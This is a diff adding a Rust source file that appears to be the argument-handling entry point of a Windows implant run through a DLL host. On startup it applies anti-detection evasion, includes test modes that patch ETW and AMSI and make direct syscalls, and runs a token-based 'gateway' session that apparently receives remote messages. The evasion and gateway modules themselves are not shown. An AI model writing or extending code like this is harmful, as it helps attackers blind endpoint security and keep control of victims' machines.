@@ -1,0 +1,81 @@
+//! Argument handling and offline modes. The DLL host passes its command tail.
+use std::sync::atomic::Ordering;
+use std::sync::mpsc::{channel, Receiver, Sender};
+
+use crate::cmd;
+use crate::json;
+use crate::net;
+use crate::os;
+
+use super::util::{pid_of_name, DEBUG};
+use super::{selftest, Flags};
+
+pub fn cli() {
+    cli_args(std::env::args().collect());
+}
+
+pub fn cli_args(args: Vec<String>) {
+    let has = |f: &str| args.iter().any(|a| a == f);
+    DEBUG.store(has("--debug"), Ordering::Relaxed);
+    super::run::install_hook();
+    if !has("--selftest") && !has("--sctest") {
+        os::evasion::apply_all();
+    }
+
+    if has("--selftest") {
+        std::process::exit(selftest::run());
+    }
+    if let Some(i) = args.iter().position(|a| a == "--ppid") {
+        let me = std::process::id();
+        let par = pid_of_name(None, Some(me)).unwrap_or(0);
+        let line = format!("pid={me} parent={par}");
+        println!("{line}");
+        if let Some(out) = args.get(i + 1) {
+            let _ = std::fs::write(out, &line);
+        }
+        std::process::exit(0);
+    }
+    if has("--sctest") {
+        println!("resolved={}", os::syscalls::direct());
+        let mut buf = vec![0u8; 64];
+        let addr = buf.as_mut_ptr();
+        println!("old={:?}", unsafe { os::syscalls::protect(addr, 64, 0x04) });
+        unsafe { std::ptr::write_volatile(addr, 0x90) };
+        println!("restored={:?}", unsafe { os::syscalls::protect(addr, 64, 0x20) });
+        println!("etw={} amsi={}", os::evasion::patch_etw(), os::evasion::patch_amsi());
+        std::process::exit(0);
+    }
+    if has("--gwtest") {
+        let (tx, rx): (Sender<json::Msg>, Receiver<json::Msg>) = channel();
+        std::thread::spawn(move || {
+            for m in rx {
+                println!("msg {} {}", m.id, m.content);
+            }
+        });
+        let mut sess = net::gateway::Session { seq: 0, sid: String::new(), own: String::new() };
+        let r = net::gateway::run(&os::config::token(), &mut sess, &tx, &|| false);
+        println!("gateway returned ok={}", r.is_ok());
+        std::process::exit(0);
+    }
+    if let Some(i) = args.iter().position(|a| a == "--hmac") {
+        // stdout is lost in a GUI-subsystem build: always write <file>.hmac
+        let Some(path) = args.get(i + 1) else {
+            std::process::exit(2);
+        };
+        match std::fs::read(path) {
+            Ok(b) => {
+                let mac = cmd::hmac_hex(&b);
+                println!("{mac}");
+                let _ = std::fs::write(format!("{path}.hmac"), &mac);
+                std::process::exit(0);
+            }
+            Err(_) => std::process::exit(2),
+        }
+    }
+
+    super::run::start(Flags {
+        now: has("--now"),
+        debug: has("--debug"),
+        wait: has("--wait"),
+    });
+}
